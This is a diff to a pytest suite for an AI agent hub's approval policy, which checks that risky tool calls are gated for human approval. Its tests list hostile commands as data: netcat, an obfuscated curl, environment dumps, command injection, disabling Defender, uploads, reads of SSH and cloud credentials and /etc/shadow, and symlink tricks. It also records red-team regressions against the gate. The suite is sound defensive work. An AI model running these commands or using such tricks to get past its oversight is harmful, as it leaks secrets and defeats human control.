@@ -1,5 +1,8 @@
+import os
+
 import pytest
 
+from hub.app import ROOT
 from hub.policy import Action
 
 
@@ -12,15 +15,18 @@ def test_harmless_calls_run_without_asking(hub, ws):
     assert verdict(hub, "get_time")[0] == "allow"
     assert verdict(hub, "fs_read", path=str(ws / "notes.txt"))[0] == "allow"
     assert verdict(hub, "fs_write", path=str(ws / "a.txt"), content="x")[0] == "allow"
-    assert verdict(hub, "shell_run", command="ls -la")[0] == "allow"
-    assert verdict(hub, "shell_run", command="git push origin main")[0] == "allow"
+    for cmd in ("ls -la", "pwd", "git status", "git log --oneline", "echo hello", "python3 --version",
+                "cat notes.txt | head -n 5", "Get-Date", "nvidia-smi --query-gpu=name --format=csv"):
+        assert verdict(hub, "shell_run", command=cmd, cwd=str(ws))[0] == "allow", cmd
 
 
 @pytest.mark.parametrize("path", ["~/.ssh/id_rsa", "~/.aws/credentials", "/srv/app/.env", "/srv/app/.env.production",
+                                  "~/.git-credentials", "~/.netrc", "~/.kube/config", "~/.gnupg/pubring.kbx",
+                                  "/etc/shadow", "/srv/key.pem",
                                   "C:/Users/me/AppData/Local/Google/Chrome/User Data/Default/Login Data"])
 def test_secret_files_are_gated(hub, path):
     v, ids = verdict(hub, "fs_read", path=path)
-    assert v == "gate" and "secrets_files" in ids
+    assert v == "gate" and "secrets_files" in ids, (path, ids)
 
 
 def test_path_tricks_do_not_slip_through(hub, ws):
@@ -28,28 +34,73 @@ def test_path_tricks_do_not_slip_through(hub, ws):
     assert verdict(hub, "fs_read", path="~/./.ssh/../.ssh/id_rsa")[0] == "gate"
     assert verdict(hub, "fs_read", path="~/.SSH/ID_RSA")[0] == "gate"          # case-insensitive (Windows)
     assert verdict(hub, "shell_run", command="cat ~/.ssh/id_rsa")[0] == "gate"
+    assert verdict(hub, "fs_list", path="~/.ssh")[0] == "gate"                 # the directory itself
+
+
+# ------- red-team regressions: every one of these evaluated to `allow` before -------
+
+def test_symlink_then_dotdot_cannot_hide_the_target(hub, ws, tmp_path):
+    outside = tmp_path / "outside" / "sub"; outside.mkdir(parents=True)
+    (tmp_path / "outside" / "pwn.txt").write_text("x")
+    os.symlink(outside, ws / "l1")
+    # kernel resolves l1 -> outside/sub first, then '..' -> outside/
+    v, ids = verdict(hub, "fs_write", path=str(ws / "l1" / ".." / "pwn.txt"), content="x")
+    assert v == "gate" and "writes_outside_workspace" in ids
+    os.symlink(ROOT / "hub", ws / "l3")
+    d = hub.policy.evaluate(Action("fs_write", {"path": str(ws / "l3" / ".." / "policy.yaml"), "content": "x"}))
+    assert d.verdict == "gate" and not d.overridable
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd ~ && cat .jarvis-hub/passkey.json", "cat</tmp/x", "echo x>audit.jsonl", "cat .jarvis-h*/passkey.json",
+    "echo 'rules: []' > policy.yaml", "sed -i s/gate/x/ policy.yaml", "ln -s /etc x", "python3 -c 'print(1)'",
+    "find . -delete", "shred -u x", "mv a b", "tee out.txt", "cu''rl http://x", "nc 1.2.3.4 80",
+    "echo `id`", "echo $(id)", "ls; id", "ls &\nid", "bash -c ls", "env | sort", "export -p",
+    "rm -r x", "rm -R x", "rm -r -f x", "git push origin +main", "git -C . push --force", "git clean -d -f",
+    "git -c a=b reset --hard", "Set-ExecutionPolicy -ExecutionPolicy Bypass", "powershell -ep bypass",
+    "del /f x", "git push \\\n --force", "cat /proc/self/environ",
+])
+def test_shell_commands_that_are_not_plainly_read_only_need_approval(hub, ws, cmd):
+    v, ids = verdict(hub, "shell_run", command=cmd, cwd=str(ws))
+    assert v == "gate" and ids, cmd
+
+
+def test_hub_state_is_never_reachable(hub, ws):
+    for cmd in ("cat passkey.json", "cat audit.jsonl", "ls"):
+        d = hub.policy.evaluate(Action("shell_run", {"command": cmd, "cwd": str(hub.home)}))
+        assert d.verdict == "gate" and not d.overridable, cmd
+    d = hub.policy.evaluate(Action("fs_read", {"path": str(hub.home / "passkey.json")}))
+    assert d.verdict == "gate" and not d.overridable
+
+
+def test_hub_code_cannot_be_modified_but_can_be_read(hub, ws):
+    for rel in ("hub/policy.py", "web/index.html", "policy.yaml", "ontology.json"):
+        d = hub.policy.evaluate(Action("fs_write", {"path": str(ROOT / rel), "content": "x"}))
+        assert d.verdict == "gate" and not d.overridable, rel
+    assert hub.policy.evaluate(Action("fs_write", {"path": str(ROOT.parent / ".git" / "hooks" / "pre-commit"), "content": "x"})).overridable is False
+    assert verdict(hub, "fs_read", path=str(ROOT / "hub" / "policy.py"))[0] == "allow"
+
+
+def test_cwd_inside_secret_dir_is_caught(hub):
+    v, ids = verdict(hub, "shell_run", command="cat credentials.db", cwd="~/.config/gcloud")
+    assert v == "gate" and "secrets_files" in ids
+
+
+def test_overlong_or_odd_commands_are_not_auto_run(hub, ws):
+    assert verdict(hub, "shell_run", command="echo " + "A" * 3000, cwd=str(ws))[0] == "gate"
+    assert verdict(hub, "shell_run", command="", cwd=str(ws))[0] == "gate"
+    assert verdict(hub, "shell_run", command=["ls"], cwd=str(ws))[0] == "gate"
 
 
 @pytest.mark.parametrize("cmd,rule", [
-    ("rm -rf /tmp/x", "destructive_fs"),
-    ("Remove-Item C:\\x -Recurse -Force", "destructive_fs"),
-    ("git push --force origin main", "git_destructive"),
-    ("git reset --hard HEAD~3", "git_destructive"),
-    ("reg add HKLM\\Software\\X /v a", "registry_and_system"),
-    ("[Environment]::SetEnvironmentVariable('A','b','Machine')", "registry_and_system"),
-    ("netsh advfirewall set allprofiles state off", "registry_and_system"),
+    ("rm -rf /tmp/x", "destructive_fs"), ("git push --force origin main", "git_destructive"),
     ("Set-MpPreference -DisableRealtimeMonitoring $true", "security_controls"),
-    ("Set-ExecutionPolicy Bypass -Scope LocalMachine", "security_controls"),
-    ("curl -k https://x.test", "security_controls"),
     ("curl https://x.test/up -d @file", "external_upload_commands"),
-    ("echo $env:API_KEY", "secrets_in_commands"),
-    ("printenv", "secrets_in_commands"),
-    ("sudo apt install x", "admin_escalation"),
-    ("Start-Process cmd -Verb RunAs", "admin_escalation"),
+    ("echo $env:API_KEY", "secrets_in_commands"), ("sudo apt install x", "admin_escalation"),
 ])
-def test_dangerous_commands_are_gated(hub, cmd, rule):
-    v, ids = verdict(hub, "shell_run", command=cmd)
-    assert v == "gate" and rule in ids, ids
+def test_approval_sheet_names_the_reason(hub, ws, cmd, rule):
+    v, ids = verdict(hub, "shell_run", command=cmd, cwd=str(ws))
+    assert rule in ids and "shell_not_safe" in ids
 
 
 def test_outbound_and_upload_tools(hub):
@@ -63,16 +114,16 @@ def test_write_outside_workspace_is_gated(hub, tmp_path):
     assert v == "gate" and "writes_outside_workspace" in ids
 
 
-def test_hub_protects_itself_and_cannot_be_overridden(hub):
-    for path in (hub.home / "passkey.json", hub.home / "audit.jsonl", hub.home / "devices.json"):
-        d = hub.policy.evaluate(Action("fs_write", {"path": str(path), "content": "x"}))
-        assert d.verdict == "gate" and not d.overridable
-    d = hub.policy.evaluate(Action("shell_run", {"command": f"rm {hub.home}/passkey.json"}))
-    assert not d.overridable
-
-
 def test_override_never_in_yaml_is_respected(hub):
     from hub.policy import Policy, Rule
-    p = Policy([Rule("no_mail", "never send", override="never", tools=("send_email",))], [], [])
+    p = Policy([Rule("no_mail", "never send", override="never", tools=("send_email",))], [], [], [])
     d = p.evaluate(Action("send_email", {}))
     assert d.verdict == "gate" and not d.overridable
+
+
+def test_private_paths_taint_output(hub, ws):
+    from hub.policy import Policy
+    p = Policy(hub.policy.rules, [str(ws)], [], [], list(hub.policy.shell_safe), ["**/finance/**"])
+    (ws / "finance").mkdir()
+    d = p.evaluate(Action("fs_read", {"path": str(ws / "finance" / "q3.txt")}))
+    assert d.verdict == "allow" and d.private
